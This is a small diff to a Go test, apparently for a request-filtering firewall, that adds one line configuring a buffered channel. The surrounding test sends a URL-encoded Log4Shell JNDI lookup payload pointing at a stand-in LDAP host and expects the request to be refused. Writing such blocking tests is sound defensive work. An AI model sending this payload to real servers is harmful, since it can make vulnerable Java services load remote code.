@@ -248,6 +248,7 @@ func TestAttackRulesLookAtWhatATemporaryRuleRefuses(t *testing.T) {
 		if err := p.Reload(); err != nil {
 			t.Fatal(err)
 		}
+		p.aside = make(chan struct{}, 1) // as on a small server
 		if w := do(p, "GET", "/search?q=%24%7Bjndi:ldap://x.example/a%7D", attacker, ""); w.Code != 403 {
 			t.Fatalf("%s: %d", mode, w.Code)
 		}
